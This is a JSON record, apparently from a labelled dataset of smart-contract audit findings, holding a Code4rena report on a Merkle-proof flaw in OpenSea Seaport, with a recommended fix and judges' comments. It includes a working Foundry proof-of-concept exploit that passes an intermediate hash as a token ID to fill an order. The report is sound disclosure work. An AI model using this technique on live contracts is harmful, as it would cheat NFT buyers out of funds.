@@ -1,0 +1,104 @@
+{
+  "assignment": {
+    "category": "merkle_airdrop",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "merkle_airdrop.hash_collision"
+    ],
+    "subcategory": "hash_collision"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "_Submitted by cmichel, also found by frangio and Spearbit_\n\n[CriteriaResolution.sol#L157](https://github.com/code-423n4/2022-05-opensea-seaport/blob/4140473b1f85d0df602548ad260b1739ddd734a5/contracts/lib/CriteriaResolution.sol#L157)<br>\n\nThe protocol allows specifying several tokenIds to accept for a single offer.<br>\nA merkle tree is created out of these tokenIds and the root is stored as the `identifierOrCriteria` for the item.<br>\nThe fulfiller then submits the actual tokenId and a proof that this tokenId is part of the merkle tree.<br>\n\nThere are no real verifications on the merkle proof that the supplied tokenId is indeed **a leaf of the merkle tree**.<br>\nIt's possible to submit an intermediate hash of the merkle tree as the tokenId and trade this NFT instead of one of the requested ones.<br>\n\nThis leads to losses for the offerer as they receive a tokenId that they did not specify in the criteria.<br>\nUsually, this criteria functionality is used to specify tokenIds with certain traits that are highly valuable. The offerer receives a low-value token that does not have these traits.\n\n### Example\n\nAlice wants to buy either NFT with tokenId 1 or tokenId 2.<br>\nShe creates a merkle tree of it and the root is `hash(1||2) = 0xe90b7bceb6e7df5418fb78d8ee546e97c83a08bbccc01a0644d599ccd2a7c2e0`.<br>\nShe creates an offer for this criteria.<br>\nAn attacker can now acquire the NFT with tokenId `0xe90b7bceb6e7df5418fb78d8ee546e97c83a08bbccc01a0644d599ccd2a7c2e0` (or, generally, any other intermediate hash value) and fulfill the trade.\n\n> One might argue that this attack is not feasible because the provided hash is random and tokenIds are generally a counter. However, this is not required in the standard.\n>\n> \"While some ERC-721 smart contracts may find it convenient to start with ID 0 and simply increment by one for each new NFT, callers SHALL NOT assume that ID numbers have any specific pattern to them, and MUST treat the ID as a 'black box'.\" [EIP721](https://eips.ethereum.org/EIPS/eip-721)\n>\n> Neither do the standard OpenZeppelin/Solmate implementations use a counter. They only provide internal `_mint(address to, uint256 id)` functions that allow specifying an arbitrary `id`. NFT contracts could let the user choose the token ID to mint, especially contracts that do not have any linked off-chain metadata like Uniswap LP positions.<br>\n> Therefore, ERC721-compliant token contracts are vulnerable to this attack.\n\n### Proof of Concept\n\nHere's a `forge` test ([gist](https://gist.github.com/MrToph/ccf5ec112b481e70dbf275aa0a3a02d6)) that shows the issue for the situation mentioned in *Example*.\n\n```solidity\ncontract BugMerkleTree is BaseOrderTest {\n    struct Context {\n        ConsiderationInterface consideration;\n        bytes32 tokenCriteria;\n        uint256 paymentAmount;\n        address zone;\n        bytes32 zoneHash;\n        uint256 salt;\n    }\n\n    function hashHashes(bytes32 hash1, bytes32 hash2)\n        internal\n        returns (bytes32)\n    {\n        // see MerkleProof.verify\n        bytes memory encoding;\n        if (hash1 <= hash2) {\n            encoding = abi.encodePacked(hash1, hash2);\n        } else {\n            encoding = abi.encodePacked(hash2, hash1);\n        }\n        return keccak256(encoding);\n    }\n\n    function testMerkleTreeBug() public resetTokenBalancesBetweenRuns {\n        // Alice wants to buy NFT ID 1 or 2 for token1. compute merkle tree\n        bytes32 leafLeft = bytes32(uint256(1));\n        bytes32 leafRight = bytes32(uint256(2));\n        bytes32 merkleRoot = hashHashes(leafLeft, leafRight);\n        console.logBytes32(merkleRoot);\n\n        Context memory context = Context(\n            consideration,\n            merkleRoot, /* tokenCriteria */\n            1e18, /* paymentAmount */\n            address(0), /* zone */\n            bytes32(0), /* zoneHash */\n            uint256(0) /* salt */\n        );\n        bytes32 conduitKey = bytes32(0);\n\n        token1.mint(address(alice), context.paymentAmount);\n        // @audit assume there's a token where anyone can acquire IDs. smaller IDs are more valuable\n        // we acquire the merkle root ID\n        test721_1.mint(address(this), uint256(merkleRoot));\n\n        _configureERC20OfferItem(\n            // start, end\n            context.paymentAmount, context.paymentAmount\n        );\n        _configureConsiderationItem(\n            ItemType.ERC721_WITH_CRITERIA,\n            address(test721_1),\n            // @audit set merkle root for NFTs we want to accept\n            uint256(context.tokenCriteria), /* identifierOrCriteria */\n            1,\n            1,\n            alice\n        );\n\n        OrderParameters memory orderParameters = OrderParameters(\n            address(alice),\n            context.zone,\n            offerItems,\n            considerationItems,\n            OrderType.FULL_OPEN,\n            block.timestamp,\n            block.timestamp + 1000,\n            context.zoneHash,\n            context.salt,\n            conduitKey,\n            considerationItems.length\n        );\n\n        OrderComponents memory orderComponents = getOrderComponents(\n            orderParameters,\n            context.consideration.getNonce(alice)\n        );\n        bytes32 orderHash = context.consideration.getOrderHash(orderComponents);\n        bytes memory signature = signOrder(\n            context.consideration,\n            alicePk,\n            orderHash\n        );\n\n        delete offerItems;\n        delete considerationItems;\n\n        /*************** ATTACK STARTS HERE ***************/\n        AdvancedOrder memory advancedOrder = AdvancedOrder(\n            orderParameters,\n            1, /* numerator */\n            1, /* denominator */\n            signature,\n            \"\"\n        );\n\n        // resolve the merkle root token ID itself\n        CriteriaResolver[] memory cr = new CriteriaResolver[](1);\n        bytes32[] memory proof = new bytes32[](0);\n        cr[0] = CriteriaResolver(\n              0, // uint256 orderIndex;\n              Side.CONSIDERATION, // Side side;\n              0, // uint256 index; (item)\n              uint256(merkleRoot), // uint256 identifier;\n              proof // bytes32[] criteriaProof;\n        );\n\n        uint256 profit = token1.balanceOf(address(this));\n        context.consideration.fulfillAdvancedOrder{\n            value: context.paymentAmount\n        }(advancedOrder, cr, bytes32(0));\n        profit = token1.balanceOf(address(this)) - profit;\n\n        // @audit could fulfill order without owning NFT 1 or 2\n        assertEq(profit, context.paymentAmount);\n    }\n}\n```\n\n### Recommended Mitigation Steps\n\nUsually, this is fixed by using a type-byte that indicates if one is computing the hash for a *leaf* or not.<br>\nAn elegant fix here is to simply [use hashes of the tokenIds](https://github.com/code-423n4/2022-05-opensea-seaport/blob/4140473b1f85d0df602548ad260b1739ddd734a5/contracts/lib/CriteriaResolution.sol#L250) as the leaves - instead of the tokenIds themselves. (Note that this is the natural way to compute merkle trees if the data size is not already the hash size.)<br>\nThen compute the leaf hash in the contract from the provided tokenId:\n\n```diff\nfunction _verifyProof(\n    uint256 leaf,\n    uint256 root,\n    bytes32[] memory proof\n) internal pure {\n    bool isValid;\n\n-    assembly {\n-        let computedHash := leaf\n+  bytes32 computedHash = keccak256(abi.encodePacked(leaf))\n  ...\n```\n\nThere can't be a collision between a leaf hash and an intermediate hash anymore as the former is the result of hashing 32 bytes, while the latter are the results of hashing 64 bytes.\n\nNote that this requires off-chain changes to how the merkle tree is generated. (Leaves must be hashed first.)\n\n**[0age (OpenSea) confirmed, but disagreed with severity](https://github.com/code-423n4/2022-05-opensea-seaport-findings/issues/168)**\n\n**[HardlyDifficult (judge) decreased severity to Medium](https://github.com/code-423n4/2022-05-opensea-seaport-findings/issues/168)**\n\n**[0xleastwood (judge) commented](https://github.com/code-423n4/2022-05-opensea-seaport-findings/issues/168#issuecomment-1163507934):**\n > The attack outlined by the warden showcases how an intermediate node of a proof can be used as leaves, potentially allowing the attacker to resolve the merkle tree to a different `tokenId`. I think in the majority of cases, this will not allow users to trade on invalid `tokenIds`, however, considering the `ERC721` specification does not enforce a standard for how NFTs are represented using `tokenIds`, the issue has some legitimacy. Because of this, I believe `medium` severity to be justified.\n\n**[0age (OpenSea) resolved](https://github.com/code-423n4/2022-05-opensea-seaport-findings/issues/168):**\n > PR: [ProjectOpenSea/seaport#316](https://github.com/ProjectOpenSea/seaport/pull/316)\n\n\n\n***\n\n",
+    "contest_id": "128",
+    "contest_link": "https://code4rena.com/contests/2022-05-opensea-seaport-contest",
+    "contest_prize_txt": "$1,000,000 USDC",
+    "finders_count": 2,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 5,
+    "github_link": "https://github.com/code-423n4/2022-05-opensea-seaport-findings/issues/168",
+    "id": "2623",
+    "impact": "MEDIUM",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "cmichel"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "frangio  Spearbit"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Merkle Tree"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Immediate Hash"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "59",
+    "protocol_name": "OpenSea",
+    "protocols_protocol": {
+      "name": "OpenSea",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Launchpad"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Liquidity manager"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "m-01-merkle-tree-criteria-can-be-resolved-by-wrong-tokenids-code4rena-opensea-opensea-seaport-contest-git",
+    "source_link": "https://code4rena.com/reports/2022-05-opensea-seaport",
+    "sponsor_link": "https://twitter.com/opensea",
+    "sponsor_name": "OpenSea",
+    "summary": "\nA bug has been identified in the code of the OpenSea Seaport protocol that allows a malicious actor to submit a tokenId that is an intermediate hash of a merkle tree instead of one of the requested tokenIds. This leads to losses for the offerer as they receive a tokenId that they did not specify in the criteria, which is usually used to specify tokenIds with certain traits that are highly valuable. An example is given to demonstrate the issue. \n\nThe recommended mitigation step is to use hashes of the tokenIds as the leaves, instead of the tokenIds themselves. This requires off-chain changes to how the merkle tree is generated, as leaves must be hashed first. This way, there can't be a collision between a leaf hash and an intermediate hash anymore as the former is the result of hashing 32 bytes, while the latter are the results of hashing 64 bytes.",
+    "title": "[M-01] Merkle Tree criteria can be resolved by wrong tokenIDs"
+  }
+}
